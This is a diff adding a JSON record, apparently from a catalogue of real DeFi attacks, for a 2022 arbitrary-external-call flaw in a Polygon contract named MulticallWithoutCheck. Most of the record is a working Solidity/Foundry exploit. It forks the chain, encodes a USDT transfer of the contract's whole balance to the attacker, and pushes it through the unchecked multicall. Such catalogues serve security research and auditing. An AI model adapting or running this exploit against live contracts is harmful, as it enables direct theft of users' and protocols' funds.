@@ -1,0 +1,27 @@
+{
+  "id": "defihack_20221024_multicallwithoutcheck",
+  "slug": "multicallwithou_arbitraryextern",
+  "vuln_type": "Arbitrary External Call Vulnerability",
+  "protocol_name": "MulticallWithoutCheck",
+  "attack_date": "2022-10-24",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "MulticallWithoutCheck - Arbitrary External Call Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// Address https://polygonscan.com/address/0x940ce652a51ebadb5df09d605dbeda95fdcf697b\ninterface Target {\n    struct Call {\n        address target;\n        bytes callData;\n        uint256 value;\n    }\n\n    function multicallWithoutCheck(\n        Call[] memory calls\n    ) external;\n}\n\ncontract ContractTest is Test {\n    struct Call {\n        address target;\n        bytes callData;\n        uint256 value;\n    }\n\n    Target target = Target(0x940cE652A51EBadB5dF09d605dBEDA95fDcF697b);\n    IERC20 USDT = IERC20(0xc2132D05D31c914a87C6611C10748AEb04B58e8F);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"polygon\", 34_743_770);\n    }\n\n    function testExploit() public {\n        uint256 USDTBlance = USDT.balanceOf(address(target));\n        bytes memory data = abi.encodeWithSignature(\"transfer(address,uint256)\", address(this), USDTBlance);\n        Target.Call memory inputData = Target.Call({target: address(USDT), callData: data, value: 0});\n        Target.Call[] memory calls = new Target.Call[](1);\n        calls[0] = inputData;\n        target.multicallWithoutCheck(calls);\n\n        emit log_named_decimal_uint(\"[End] Attacker USDT balance after exploit\", USDT.balanceOf(address(this)), 6);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-10/MulticallWithoutCheck_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false
+  }
+}
